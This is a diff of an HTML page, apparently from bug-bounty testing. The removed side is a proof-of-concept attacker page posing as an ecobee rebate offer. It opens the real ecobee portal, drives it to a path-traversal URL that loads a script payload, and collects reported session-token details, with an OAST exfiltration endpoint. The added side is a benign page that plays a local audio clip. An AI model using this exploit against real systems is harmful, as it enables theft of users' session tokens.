@@ -1,203 +1,161 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>ecobee winter rebate</title>
+<title>Claim Award</title>
 <style>
-  :root { --green:#0b8f4d; --ink:#17211b; --muted:#5c6b62; --line:#d9e2dc; --bg:#f3f7f4; }
-  * { box-sizing:border-box; }
-  body { margin:0; background:var(--bg); color:var(--ink); font:16px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif; }
-  .wrap { max-width:900px; margin:0 auto; padding:28px 20px 48px; }
-  .card { background:#fff; border:1px solid var(--line); border-radius:14px; padding:26px 28px; box-shadow:0 6px 24px rgba(23,33,27,.06); margin-bottom:20px; }
-  .brand { display:flex; align-items:center; gap:10px; color:var(--green); font-weight:700; letter-spacing:.2px; }
-  .dot { width:12px; height:12px; border-radius:50%; background:var(--green); display:inline-block; }
-  h1 { margin:10px 0 6px; font-size:30px; line-height:1.2; }
-  h2 { margin:0 0 12px; font-size:19px; }
-  h3 { margin:18px 0 6px; font-size:14px; text-transform:uppercase; letter-spacing:.6px; color:var(--muted); }
-  .lead { margin:0 0 20px; color:var(--muted); }
-  button#go { appearance:none; border:0; border-radius:10px; background:var(--green); color:#fff; font-size:18px; font-weight:700; padding:14px 26px; cursor:pointer; box-shadow:0 4px 12px rgba(11,143,77,.28); }
-  button#go:hover { filter:brightness(1.06); }
-  button#go:active { transform:translateY(1px); }
-  .hint { margin:12px 0 0; color:var(--muted); font-size:13px; }
-  .proof { border-left:5px solid #b00; }
-  .badge { display:inline-block; padding:5px 10px; border-radius:999px; background:#eef2ef; color:#33433a; font:600 13px ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; margin-bottom:12px; }
-  .badge.ok { background:#e6f6ed; color:#0b6b3a; }
-  .badge.warn { background:#fff1e0; color:#8a4b00; }
-  table { border-collapse:collapse; width:100%; font-size:13px; }
-  td { padding:6px 8px; vertical-align:top; border-top:1px solid var(--line); word-break:break-all; }
-  td.k { width:170px; color:var(--muted); white-space:nowrap; }
-  code, pre { font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; }
-  pre { background:#0f1a14; color:#d9f2e3; border-radius:10px; padding:12px 14px; overflow:auto; font-size:12px; line-height:1.45; margin:0; max-height:280px; white-space:pre-wrap; word-break:break-all; }
-  #recv { background:#f7f9f7; color:#17211b; border:1px solid var(--line); }
-  .row { display:flex; gap:10px; align-items:center; flex-wrap:wrap; }
+  html, body { height: 100%; margin: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: #f4f6fb; color: #1d2433;
+    display: flex; align-items: center; justify-content: center;
+  }
+  main {
+    background: #fff; border-radius: 14px; padding: 36px 40px; max-width: 460px; width: 90%;
+    box-shadow: 0 6px 24px rgba(20, 30, 60, .12); text-align: center;
+  }
+  h1 { margin: 0 0 8px; font-size: 26px; }
+  p { margin: 0 0 24px; color: #4a5368; }
+  #claim {
+    font-size: 20px; font-weight: 600; padding: 14px 36px; border: 0; border-radius: 10px;
+    background: #1a73e8; color: #fff; cursor: pointer;
+  }
+  #claim:hover { background: #1765cc; }
+  #claim:focus-visible { outline: 3px solid #8ab4f8; outline-offset: 2px; }
+  #status { margin-top: 20px; font-size: 14px; color: #4a5368; min-height: 1.4em; }
+  #log { margin: 14px 0 0; padding: 0; list-style: none; font: 12px/1.5 ui-monospace, Menlo, monospace;
+         color: #6b7489; text-align: left; max-height: 9em; overflow: auto; }
 </style>
 </head>
 <body>
-<div class="wrap">
-  <section class="card">
-    <div class="brand"><span class="dot"></span> ecobee home energy</div>
-    <h1>ecobee winter rebate</h1>
-    <p class="lead">See whether your connected home qualifies for the winter energy rebate.</p>
-    <div class="row">
-      <button id="go" type="button">Check my rebate</button>
-    </div>
-    <p class="hint">Opens ecobee.com in a new window. An active ecobee session is required.</p>
-  </section>
+<main>
+  <h1>Award Demo</h1>
+  <p>The audio plays when this page loads. Press the button to play it again.</p>
+  <button id="claim" type="button">Claim Award</button>
+  <div id="status" role="status" aria-live="polite">Loading audio…</div>
+  <ul id="log"></ul>
+</main>
 
-  <section class="card proof">
-    <h2>F-12 OAST PoC &mdash; status (proof)</h2>
-    <div id="badge" class="badge">Waiting for click</div>
-    <table>
-      <tr><td class="k">marker</td><td><code id="marker"></code></td></tr>
-      <tr><td class="k">attacker page origin</td><td><code id="self-origin"></code></td></tr>
-      <tr><td class="k">payload (Contentful BMP+JS)</td><td><code id="payload-url"></code></td></tr>
-      <tr><td class="k">exfil target (OAST)</td><td><code id="exfil-url"></code></td></tr>
-      <tr><td class="k">popup wait</td><td><code id="wait-ms"></code></td></tr>
-      <tr><td class="k">traversal hash</td><td><code id="target"></code></td></tr>
-    </table>
-    <h3>Event log</h3>
-    <pre id="log"></pre>
-    <h3>postMessage from https://www.ecobee.com</h3>
-    <pre id="recv">No message yet.</pre>
-  </section>
-</div>
+<!-- Local audio file only: no external dependencies. -->
+<audio id="speech" src="speech_zh-CN.mp3" preload="auto" autoplay playsinline></audio>
 
 <script>
 (function () {
   "use strict";
-  var PAYLOAD_URL = "https://images.ctfassets.net/y6ajd1o4s0ij/42NDpksNqlAI2N0JsSXnPO/c60381cc49a465d988ba3e78be70bd0f/f12_oast_payload.bmp";
-  var EXFIL_URL = "https://8luaehgfoiwv1qrmqm543dvygpmga6yv.oastify.com/collect";
-  var MARKER = "F12-OAST-20261214T213807Z-80569607";
-  var WAIT_MS = 12000;
-  var PORTAL_URL = "https://www.ecobee.com/consumerportal/index.html#/devices";
-
-  var state = window.__F12OAST_ATTACKER = {
-    marker: MARKER,
-    payloadUrl: PAYLOAD_URL,
-    exfilUrl: EXFIL_URL,
-    waitMs: WAIT_MS,
-    portalUrl: PORTAL_URL,
-    clicked: false,
-    clickTs: null,
-    popupOpened: null,
-    traversalTs: null,
-    traversalUrl: null,
-    log: [],
-    received: [],
-    messages: []
-  };
-  var popupRef = null;
-  var badge = document.getElementById("badge");
+  var SRC = "speech_zh-CN.mp3";
+  var audio = document.getElementById("speech");
+  var button = document.getElementById("claim");
+  var statusEl = document.getElementById("status");
   var logEl = document.getElementById("log");
-  var recvEl = document.getElementById("recv");
+  var t0 = performance.now();
 
-  function setBadge(text, cls) {
-    badge.textContent = text;
-    badge.className = "badge" + (cls ? " " + cls : "");
-  }
-  function log(s) {
-    var line = "[" + new Date().toISOString() + "] " + s;
-    state.log.push(line);
-    logEl.textContent = state.log.join("\n");
+  // State exposed for automated verification (read-only use).
+  var state = window.__demo = {
+    autoplay: "pending",   // "pending" | "playing" | "blocked:<ErrorName>"
+    plays: [],             // {via, ok, at, error?}
+    events: []             // media events with timestamps
+  };
+
+  function ms() { return Math.round(performance.now() - t0); }
+  function log(msg) {
+    state.events.push({ t: ms(), msg: msg });
+    var li = document.createElement("li");
+    li.textContent = "[" + (ms() / 1000).toFixed(2) + "s] " + msg;
+    logEl.appendChild(li);
     logEl.scrollTop = logEl.scrollHeight;
   }
-  function travUrl(u) {
-    var view = "..\\..\\..\\..\\_next\\image?url=" + encodeURIComponent(u) + "&w=640&q=75&x=";
-    var enc = view.replace(/%/g, "%25").replace(/\\/g, "%5C").replace(/\?/g, "%3F");
-    return "https://www.ecobee.com/consumerportal/index.html#/my-apps/" + enc + "/details";
+  function setStatus(msg) { statusEl.textContent = msg; }
+
+  // Start playback. `restart` rewinds to 0 so every click plays the full clip.
+  // Returns a promise that resolves true when playback actually started.
+  function play(via, restart) {
+    if (restart) { try { audio.currentTime = 0; } catch (e) {} }
+    var p;
+    try { p = audio.play(); } catch (e) { p = Promise.reject(e); }
+    if (!p || typeof p.then !== "function") { p = Promise.resolve(); }
+    return p.then(function () {
+      state.plays.push({ via: via, ok: true, at: ms() });
+      log("play() OK via " + via);
+      return true;
+    }, function (err) {
+      var name = (err && err.name) || "Error";
+      state.plays.push({ via: via, ok: false, at: ms(), error: name });
+      log("play() rejected via " + via + ": " + name);
+      return false;
+    });
   }
 
-  var TARGET = travUrl(PAYLOAD_URL);
-  state.traversalUrl = TARGET;
-  document.getElementById("marker").textContent = MARKER;
-  document.getElementById("self-origin").textContent = location.origin;
-  document.getElementById("payload-url").textContent = PAYLOAD_URL;
-  document.getElementById("exfil-url").textContent = EXFIL_URL;
-  document.getElementById("wait-ms").textContent = WAIT_MS + " ms";
-  document.getElementById("target").textContent = TARGET;
+  // Click path. audio.play() is called synchronously inside the click handler,
+  // so it runs with the user activation that the click grants. Browsers allow
+  // that even when they block autoplay. If the element still refuses (for example
+  // the media is in an error state), a fresh Audio object is tried while the
+  // activation is still valid.
+  function onClaim() {
+    autoplayFallbackArmed = false;
+    play("click", true).then(function (ok) {
+      if (ok) return;
+      var a2 = new Audio(SRC);
+      a2.play().then(function () {
+        state.plays.push({ via: "click-fallback", ok: true, at: ms() });
+        log("play() OK via click-fallback (new Audio)");
+        setStatus("Playing…");
+      }, function (err) {
+        state.plays.push({ via: "click-fallback", ok: false, at: ms(), error: err && err.name });
+        log("click-fallback rejected: " + (err && err.name));
+        setStatus("Playback failed: " + (err && err.name));
+      });
+    });
+  }
+  button.addEventListener("click", onClaim);
 
-  window.addEventListener("message", function (ev) {
-    var rec = { ts: new Date().toISOString(), origin: ev.origin, data: ev.data };
-    if (state.messages.length < 50) state.messages.push(rec);
-    if (!ev.data || ev.data.type !== "F12OAST") {
-      log("ignored message from " + ev.origin + " (type=" + (ev.data && ev.data.type) + ")");
-      return;
-    }
-    if (ev.origin !== "https://www.ecobee.com") {
-      log("rejected F12OAST message from unexpected origin " + ev.origin);
-      return;
-    }
-    var d = ev.data;
-    state.received.push(d);
-    var ex = d.exfil || {};
-    var sourceMatch = !!(popupRef && ev.source === popupRef);
-    log("postMessage from " + ev.origin + " sourceMatchesPopup=" + sourceMatch +
-        " marker=" + d.marker + " tokenLen=" + d.tokenLen +
-        " account=" + d.account + " beaconQueued=" + ex.beaconQueued +
-        " fetchResolved=" + ex.fetchResolved);
-    recvEl.textContent = JSON.stringify({
-      origin: ev.origin,
-      sourceMatchesPopup: sourceMatch,
-      type: d.type,
-      marker: d.marker,
-      ranAt: d.ranAt,
-      xssOrigin: d.origin,
-      isTop: d.isTop,
-      hasToken: d.hasToken,
-      tokenLen: d.tokenLen,
-      tokenPrefix: d.tokenPrefix,
-      account: d.account,
-      exfil: ex,
-      href: d.href
-    }, null, 2);
-    if (d.hasToken && d.tokenLen > 0) {
-      setBadge("XSS CONFIRMED: _TOKEN " + d.tokenLen + " chars on " + d.origin, "ok");
-    } else {
-      setBadge("Script executed on " + d.origin + " but _TOKEN was not present", "warn");
-    }
-  });
-
-  document.getElementById("go").addEventListener("click", function () {
-    if (state.clicked) {
-      log("button already clicked; ignoring repeat");
-      return;
-    }
-    state.clicked = true;
-    state.clickTs = new Date().toISOString();
-    log("button clicked (trusted user gesture)");
-    var w = null;
-    try {
-      w = window.open(PORTAL_URL, "v");
-    } catch (e) {
-      log("window.open error: " + e);
-    }
-    popupRef = w;
-    state.popupOpened = !!w;
-    log("first-party portal popup opened=" + !!w + " url=" + PORTAL_URL);
-    setBadge("Waiting " + WAIT_MS + " ms for portal boot...", "warn");
-    setTimeout(function () {
-      state.traversalTs = new Date().toISOString();
-      log("wait complete; setting popup location to traversal hash");
-      try {
-        if (!w) {
-          w = window.open("", "v");
-          popupRef = w;
-          log("re-acquired named popup window=" + !!w);
-        }
-        if (w) {
-          w.location = TARGET;
-          log("popup location set -> traversal hash");
-        } else {
-          log("popup handle unavailable; traversal not sent");
-        }
-      } catch (e) {
-        log("popup navigation error: " + e);
+  // Autoplay path: the autoplay attribute plus an explicit play() on load.
+  // If the browser's autoplay policy blocks it, playback starts on the first
+  // interaction anywhere on the page.
+  var autoplayFallbackArmed = false;
+  function tryAutoplay() {
+    if (!audio.paused) { state.autoplay = "playing"; return; }
+    play("load", false).then(function (ok) {
+      if (ok) {
+        state.autoplay = "playing";
+        return;
       }
-    }, WAIT_MS);
+      var last = state.plays[state.plays.length - 1];
+      state.autoplay = "blocked:" + (last && last.error);
+      setStatus("Autoplay was blocked by the browser. Press \u201cClaim Award\u201d to play.");
+      autoplayFallbackArmed = true;
+    });
+  }
+  function firstInteraction(ev) {
+    if (!autoplayFallbackArmed) return;
+    if (ev.target === button || button.contains(ev.target)) return; // the click handler covers this case
+    autoplayFallbackArmed = false;
+    play("first-interaction", true);
+  }
+  ["pointerdown", "keydown", "touchstart"].forEach(function (type) {
+    document.addEventListener(type, firstInteraction, { capture: true });
   });
 
-  log("attacker page ready; origin=" + location.origin);
+  // Status and event logging.
+  ["loadedmetadata", "canplaythrough", "playing", "pause", "ended", "error"].forEach(function (type) {
+    audio.addEventListener(type, function () {
+      var extra = type === "loadedmetadata" ? " (" + audio.duration.toFixed(2) + "s)" :
+                  type === "error" ? " (code " + (audio.error && audio.error.code) + ")" : "";
+      log(type + extra);
+      if (type === "playing") {
+        if (state.autoplay === "pending") state.autoplay = "playing";
+        setStatus("Playing…");
+      }
+      if (type === "ended") setStatus("Finished. Press \u201cClaim Award\u201d to play again.");
+      if (type === "error") setStatus("Could not load the audio file.");
+    });
+  });
+  audio.addEventListener("timeupdate", function () {
+    if (!audio.paused) setStatus("Playing… " + audio.currentTime.toFixed(1) + " / " + (audio.duration || 0).toFixed(1) + " s");
+  });
+
+  if (document.readyState === "complete") tryAutoplay();
+  else window.addEventListener("load", tryAutoplay);
 })();
 </script>
 </body>
